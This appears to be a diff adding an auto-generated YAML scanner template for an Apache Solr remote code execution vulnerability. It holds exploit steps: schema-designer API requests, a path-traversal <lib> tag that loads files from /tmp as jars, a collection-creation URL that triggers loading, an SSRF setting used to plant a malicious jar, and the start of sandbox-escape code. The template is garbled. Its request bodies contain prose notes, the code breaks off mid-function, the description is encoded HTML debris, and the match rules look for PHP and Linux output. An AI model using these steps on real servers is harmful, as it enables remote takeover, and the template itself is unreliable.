@@ -1,0 +1,165 @@
+Id:
+VulnIde: 'vuln-Tss-4741'
+Name: 'CVE-2023-17224Apache Solr远程代码执行漏洞'
+CVEId: 'CVE-2023-17224'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/api/schema-designer/prep?configSet=test3&copyFrom=_default&wt=json'
+    Headers: |-
+      X-Requested-With: XMLHttpRequest
+    PostData: |-
+      这里我们只是引用了系统的配置集文件，我们虽然不能上传自己的配置文件，但是通过对schema-designer RESTAPI接口的恶意利用，可以实现修改solrconfig.xml
+      首先调用analay接口触发分析
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/api/schema-designer/analyze?_=1684860367165&configSet=test2&enableDynamicFields=true&enableFieldGuessing=true&enableNestedDocs=false&languages=*&wt=json'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: application/json, text/plain, */*
+      Content-type: application/csv
+      X-Requested-With: XMLHttpRequest
+      Referer: http://192.168.220.77:8983/solr/
+    PostData: |-
+      第二部实现修改solrconfig.xml 文件
+      http://192.168.220.77:8983/api/schema-designer/file?_=1684860367165&configSet=test2&file=solrconfig.xml&wt=json
+      xxxx solrconfig文件内容
+      现在，我们可以获取到一个自定义的solrconfig.xml，添加lib标签
+      <lib dir="../../../../../../../../../../tmp/" regex=".*.tmp" />
+      至此为止，实现了solrconfig.xml 的修改。
+      还有两个问题：
+      1.怎么触发solrconfig.xml 的加载
+      2.但是我们缺少上传接口来上传恶意的jar文件
+      2.触发solrconfig.xml 加载
+      先看第一个，collections 原本只能调用系统内置配置集文件，通过恶意利用可以实现调用schema-designer修改后的solrconfig.xml,
+      根据调试，这里的collection.configNam参数直接在基础上加上.designer_即可
+      http://192.168.220.77:8983/solr/admin/collections?action=CREATE&collection.configName=._designer_test2&name=cc2&numShards=1&replicationFactor=1&router.name=compositeId&wt=json
+      整个过程会触发solrconfig.xml 加载，从而触发core init过程，加载lib标签，调用栈如下
+      initLibs:952, SolrConfig (org.apache.solr.core)
+      <init>:247, SolrConfig (org.apache.solr.core)
+      readFromResourceLoader:157, SolrConfig (org.apache.solr.core)
+      createSolrConfig:294, ConfigSetService (org.apache.solr.core)
+      loadConfigSet:247, ConfigSetService (org.apache.solr.core)
+      createFromDescriptor:1656, CoreContainer (org.apache.solr.core)
+      create:1532, CoreContainer (org.apache.solr.core)
+      lambda$static$0:111, CoreAdminOperation (org.apache.solr.handler.admin)
+      execute:-1, CoreAdminOperation$$Lambda$541/0x00000008010adb50 (org.apache.solr.handler.admin)
+      execute:398, CoreAdminOperation (org.apache.solr.handler.admin)
+      call:354, CoreAdminHandler$CallInfo (org.apache.solr.handler.admin)
+      handleRequestBody:219, CoreAdminHandler (org.apache.solr.handler.admin)
+      handleRequest:224, RequestHandlerBase (org.apache.solr.handler)
+      3.上传jar文件
+      第二个问题，通过对org.apache.solr.core.SolrConfig代码分析，发现在solrconfig.xml 解析时，可以重置系统默认的ssrf，重置为true后，可以触发ssrf
+      需要指定字段
+      <requestParsers enableRemoteStreaming="true" multipartUploadLimitInKB="2048000" formdataUploadLimitInKB="2048" addHttpRequestToContext="true"/>
+      至此，我们就可以通过ssrf进行临时文件注入，将恶意jar注入到系统中，再触发热加载，注意，这里ssrf的点，必须是上面新建好的collection名称，否则ssrf无效
+      这里要注意solr通过SPI加载jar包，jar包构造有些不同，见附件
+      4.windows沙箱逃逸
+      windows不同于linux，solr.cmd中默认开启了java沙箱，禁止了Runtime.exec的执行，虽然可以加载class，但是不能执行命令
+      security配置如下，C:\Users\Administrator\Downloads\solr-9.2.1\server\etc\security.policy
+      可以看到没有禁用unsaf，这里给出沙箱逃逸代码
+      public static void bypassSandbox(){
+      try {
+      Field unsafeField = Unsafe.class.getDeclaredField("theUnsafe");
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-17224Apache Solr远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E-2023-17224Apache Solr远程代码执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/664608e9af372.docx" title="XVE-2023-17224Apache Solr远程代码执行漏洞.docx"%3EXVE-2023-17224Apache Solr远程代码执行漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  1.修改sorlconfig.xml
+  schema-designer允许使用默认自带_default configset配置集文件新建Schema，配置集文件中最重要的为solrconfig.xml，
+  solrconfig.xml 为core加载的核心，core在初始化时，会加载solrconfig.xml文件，动态加载jar文件，看源码可知，在org.apache.solr.core.SolrConfig#SolrConfig 构造函数中，存在此漏洞关键点initLibs 方法org.apache.solr.core.SolrConfig#initLibs，它会读取SolrConfig.xml 中的<lib>标签中的值，去动态加载符合正则的文件当作jar包加载入jvm当中。
+  代码实现，lib动态加载如下：org.apache.solr.core.SolrConfig#initLibs
+  所以构造恶意solrconfig.xml 添加lib标签即可，
+  首先RESTAPI schema-designer 新建Schema
+  POST /api/schema-designer/prep?configSet=test3&copyFrom=_default&wt=json HTTP/1.1
+  Host: 192.168.220.77:8983
+  X-Requested-With: XMLHttpRequest
+  Content-Length: 0
+  这里我们只是引用了系统的配置集文件，我们虽然不能上传自己的配置文件，但是通过对schema-designer RESTAPI接口的恶意利用，可以实现修改solrconfig.xml
+  首先调用analay接口触发分析
+  POST /api/schema-designer
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5578）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105578
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-17224Apache Solr远程代码执行漏洞
+    Description: |
+      【语料描述】CVE-2023-17224Apache Solr远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E-2023-17224Apache Solr远程代码执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/664608e9af372.docx" title="XVE-2023-17224Apache Solr远程代码执行漏洞.docx"%3EXVE-2023-17224Apache Solr远程代码执行漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      1.修改sorlconfig.xml
+      schema-designer允许使用默认自带_default configset配置集文件新建Schema，配置集文件中最重要的为solrconfig.xml，
+      solrconfig.xml 为core加载的核心，core在初始化时，会加载solrconfig.xml文件，动态加载jar文件，看源码可知，在org.apache.solr.core.SolrConfig#SolrConfig 构造函数中，存在此漏洞关键点initLibs 方法org.apache.solr.core.SolrConfig#initLibs，它会读取SolrConfig.xml 中的<lib>标签中的值，去动态加载符合正则的文件当作jar包加载入jvm当中。
+      代码实现，lib动态加载如下：org.apache.solr.core.SolrConfig#initLibs
+      所以构造恶意solrconfig.xml 添加lib标签即可，
+      首先RESTAPI schema-designer 新建Schema
+      POST /api/schema-designer/prep?configSet=test3&copyFrom=_default&wt=json HTTP/1.1
+      Host: 192.168.220.77:8983
+      X-Requested-With: XMLHttpRequest
+      Content-Length: 0
+      这里我们只是引用了系统的配置集文件，我们虽然不能上传自己的配置文件，但是通过对schema-designer RESTAPI接口的恶意利用，可以实现修改solrconfig.xml
+      首先调用analay接口触发分析
+      POST /api/schema-designer
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5578）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5578)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5578). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
